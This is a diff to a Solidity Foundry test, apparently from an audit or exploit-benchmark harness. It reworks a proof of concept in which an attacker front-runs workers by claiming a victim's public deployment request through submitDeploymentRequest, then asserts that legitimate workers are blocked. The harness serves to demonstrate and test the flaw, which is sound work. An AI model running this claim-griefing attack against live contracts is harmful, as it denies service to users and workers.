@@ -1,72 +1,39 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
-import "../MockERC20.sol";
 
 contract Exploit_213_L06_r1 is ExhibitHarness {
-    address constant USER = address(0xB0B);
-    address constant WORKER = address(0xC0FFEE);
-    address constant ATTACKER = address(0xBAD);
-
     function exploit() internal override {
+        address victim = address(0xB0B);
+        address worker1 = address(0xC0FFEE);
+        address worker2 = address(0xDEAD);
+        address attacker = address(0xA11CE);
+
+        _victim(victim);
+        _attacker(attacker);
+        _protocol(address(blueprint));
         _impact("token_decimals", 18);
         _impact("cond_front_run", 1);
-        _victim(USER);
-        _attacker(ATTACKER);
-        _protocol(address(blueprint));
-        _measureToken(address(mockToken));
 
-        _setupPayments();
-        _fundUser();
+        bytes32 p1 = keccak256("project-1");
+        bytes32 p2 = keccak256("project-2");
 
-        // Baseline: a fresh public request can be claimed by a legitimate worker.
-        bytes32 pidA = keccak256("projA");
-        bytes32 reqA = _createPublicRequest(pidA);
-        vm.prank(WORKER);
-        bool okBefore = _probe("workerClaim", address(blueprint), _claimData(pidA, reqA));
+        vm.startPrank(victim);
+        bytes32 req1 = blueprint.createProjectIDAndDeploymentRequest(p1, "proposal-1", "url-1");
+        bytes32 req2 = blueprint.createProjectIDAndDeploymentRequest(p2, "proposal-2", "url-2");
+        vm.stopPrank();
 
-        // Attack: user creates a fresh paid public request (dummy private worker);
-        // attacker grabs it as worker and never deploys.
-        bytes32 pidB = keccak256("projB");
-        bytes32 reqB = _createPaidPublicRequest(pidB);
+        bytes memory data1 = abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", p1, req1);
+        vm.prank(worker1);
+        bool okBefore = _probe("submitDeploymentRequest", address(blueprint), data1);
+        assertTrue(okBefore, "legitimate claim before attack failed");
 
-        vm.prank(ATTACKER);
-        (bool claimed,) = address(blueprint).call(_claimData(pidB, reqB));
-        assertTrue(claimed, "attacker claim failed");
+        vm.prank(attacker);
+        blueprint.submitDeploymentRequest(p2, req2);
 
-        (, address w) = blueprint.requestDeploymentStatus(reqB);
-        assertEq(w, ATTACKER, "attacker is not the worker");
-
-        // After attack: legitimate worker can no longer claim the fresh request.
-        vm.prank(WORKER);
-        bool okAfter = _probe("workerClaim", address(blueprint), _claimData(pidB, reqB));
-
-        assertTrue(okBefore, "baseline claim failed");
-        assertFalse(okAfter, "attacker did not block worker claim");
-    }
-
-    function _claimData(bytes32 pid, bytes32 req) private pure returns (bytes memory) {
-        return abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid, req);
-    }
-
-    function _setupPayments() private {
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
-    }
-
-    function _fundUser() private {
-        mockToken.mint(USER, 1000e18);
-        vm.prank(USER);
-        mockToken.approve(address(blueprint), type(uint256).max);
-    }
-
-    function _createPublicRequest(bytes32 pid) private returns (bytes32) {
-        vm.prank(USER);
-        return blueprint.createProjectIDAndPrivateDeploymentRequest(pid, "proposal", dummyAddress, "url");
-    }
-
-    function _createPaidPublicRequest(bytes32 pid) private returns (bytes32) {
-        vm.prank(USER);
-        return blueprint.createAgentWithToken(pid, "proposal", dummyAddress, "url", address(mockToken));
+        bytes memory data2 = abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", p2, req2);
+        vm.prank(worker2);
+        bool okAfter = _probe("submitDeploymentRequest", address(blueprint), data2);
+        assertFalse(okAfter, "legitimate claim after attack succeeded");
     }
 }
